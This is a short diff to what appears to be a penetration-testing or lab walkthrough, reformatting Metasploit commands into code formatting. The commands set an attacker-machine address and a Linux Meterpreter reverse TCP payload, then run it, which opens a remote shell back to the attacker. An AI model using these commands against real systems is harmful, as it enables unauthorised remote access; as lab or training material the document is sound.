@@ -1,5 +1,9 @@
-set LHOST <IP_OF_OUR_ATTACKING_MACHINE>
-set PAYLOAD linux/x86/meterpreter/reverse_tcp
+`set LHOST <IP_OF_OUR_ATTACKING_MACHINE>`
+
+
+`set PAYLOAD linux/x86/meterpreter/reverse_tcp`
+
+
 run
 
 
